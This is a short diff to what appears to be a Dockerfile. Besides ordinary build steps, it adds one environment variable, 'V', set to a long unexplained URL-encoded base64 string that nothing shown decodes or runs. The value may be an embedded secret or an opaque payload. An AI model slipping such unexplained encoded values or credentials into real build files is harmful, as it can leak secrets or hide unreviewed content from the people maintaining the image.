@@ -28,6 +28,7 @@ COPY . /app
 ENV LOG_LEVEL=info
 WORKDIR /app
 RUN apt-get update && apt-get install -y --no-install-recommends ca-certificates
+ENV V="F%2FW44EBtCLUbwg5YwHblyXWCUepmrKzjnE3JjOMh0q8WTFk3vRh4lCl3g9pkB8gU261m46qy3Q3loYkchtxwyg%3D%3D"
 EXPOSE 8080
 # runtime defaults
 ENV LOG_LEVEL=info
